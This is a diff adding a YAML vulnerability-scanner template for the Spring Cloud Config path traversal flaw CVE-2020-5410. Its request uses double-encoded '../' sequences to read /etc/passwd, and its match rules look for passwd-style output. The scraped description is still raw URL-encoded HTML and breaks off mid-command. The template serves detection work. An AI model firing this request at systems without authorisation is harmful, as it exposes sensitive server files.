@@ -1,0 +1,111 @@
+Id:
+VulnIde: 'vuln-Tss-6285'
+Name: 'Spring Cloud Config 目录穿越漏洞 (CVE-2020-5410) 复现'
+CVEId: 'CVE-2020-5410'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/..%252F..%252F..%252F..%252F..%252F..%252F..%252F..%252F..%252F..%252F..%252Fetc%252Fpasswd%23foo/development'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/88.0.4324.150 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Spring Cloud Config 目录穿越漏洞 (CVE-2020-5410) 复现
+  
+  【复现要点（语料节选）】
+  %3Cblockquote%3E
+  %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/X4dlpj_m_F9Yhk_vgo5-RQ"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+  %3C/blockquote%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719684921174354.png" alt="image"%3E%3C/p%3E
+  %3Ch5%3ESpring Cloud Config 目录穿越漏洞%3C/h5%3E
+  %3Ch5%3E(CVE-2020-5410)%3C/h5%3E
+  %3Cp%3E一、漏洞简介%3C/p%3E
+  %3Cp%3ESpring Cloud Config 是 Spring Cloud 中用于分布式配置管理的组件，Spring Cloud Config 为分布式系统中的外部配置提供服务器和客户端支持。2.2.3 之前的 2.2.x 版本，2.1.9 之前的 2.1.x 版本以及较旧的不受支持的版本允许应用程序通过 spring-cloud-config-server 模块提供任意配置文件。恶意用户或攻击者可以使用特制 URL 发送请求，可能导致目录遍历攻击。%3C/p%3E
+  %3Cp%3E二、影响版本%3C/p%3E
+  %3Cp%3ESpring Cloud Config: 2.2.0 to 2.2.2%3C/p%3E
+  %3Cp%3ESpring Cloud Config: 2.1.0 to 2.1.8%3C/p%3E
+  %3Cp%3E三、漏洞环境 & 漏洞复现%3C/p%3E
+  %3Cp%3E环境一：%3C/p%3E
+  %3Cp%3E下载 v2.2.2 版本并解压：%3C/p%3E
+  %3Cp%3Ewget %3Ca href="https://github.com/spring-cloud/spring-cloud-config/archive/v2.2.2.RELEASE.tar.gz"%3Ehttps://github.com/spring-cloud/spring-cloud-config/archive/v2.2.2.RELEASE.tar.gz%3C/a%3E tar -zxvf v2.2.2.RELEASE.tar.gz%3C/p%3E
+  %3Cp%3E启动：%3C/p%3E
+  %3Cp%3Ecd spring-cloud-config-2.2.2.RELEASE/spring-cloud-config-server ../mvnw spring-b
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-12400）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112400
+  https://mp.weixin.qq.com/s/X4dlpj_m_F9Yhk_vgo5-RQ
+  https://github.com/spring-cloud/spring-cloud-config/archive/v2.2.2.RELEASE.tar.gz
+  https://github.com/spring-cloud/spring-cloud-config/archive/v2.2.2.RELEASE.tar.gz%3C/a%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Spring Cloud Config 目录穿越漏洞 (CVE-2020-5410) 复现
+    Description: |
+      【语料描述】Spring Cloud Config 目录穿越漏洞 (CVE-2020-5410) 复现
+      
+      【复现要点（语料节选）】
+      %3Cblockquote%3E
+      %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/X4dlpj_m_F9Yhk_vgo5-RQ"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+      %3C/blockquote%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719684921174354.png" alt="image"%3E%3C/p%3E
+      %3Ch5%3ESpring Cloud Config 目录穿越漏洞%3C/h5%3E
+      %3Ch5%3E(CVE-2020-5410)%3C/h5%3E
+      %3Cp%3E一、漏洞简介%3C/p%3E
+      %3Cp%3ESpring Cloud Config 是 Spring Cloud 中用于分布式配置管理的组件，Spring Cloud Config 为分布式系统中的外部配置提供服务器和客户端支持。2.2.3 之前的 2.2.x 版本，2.1.9 之前的 2.1.x 版本以及较旧的不受支持的版本允许应用程序通过 spring-cloud-config-server 模块提供任意配置文件。恶意用户或攻击者可以使用特制 URL 发送请求，可能导致目录遍历攻击。%3C/p%3E
+      %3Cp%3E二、影响版本%3C/p%3E
+      %3Cp%3ESpring Cloud Config: 2.2.0 to 2.2.2%3C/p%3E
+      %3Cp%3ESpring Cloud Config: 2.1.0 to 2.1.8%3C/p%3E
+      %3Cp%3E三、漏洞环境 & 漏洞复现%3C/p%3E
+      %3Cp%3E环境一：%3C/p%3E
+      %3Cp%3E下载 v2.2.2 版本并解压：%3C/p%3E
+      %3Cp%3Ewget %3Ca href="https://github.com/spring-cloud/spring-cloud-config/archive/v2.2.2.RELEASE.tar.gz"%3Ehttps://github.com/spring-cloud/spring-cloud-config/archive/v2.2.2.RELEASE.tar.gz%3C/a%3E tar -zxvf v2.2.2.RELEASE.tar.gz%3C/p%3E
+      %3Cp%3E启动：%3C/p%3E
+      %3Cp%3Ecd spring-cloud-config-2.2.2.RELEASE/spring-cloud-config-server ../mvnw spring-b
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-12400）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-12400)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-12400). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
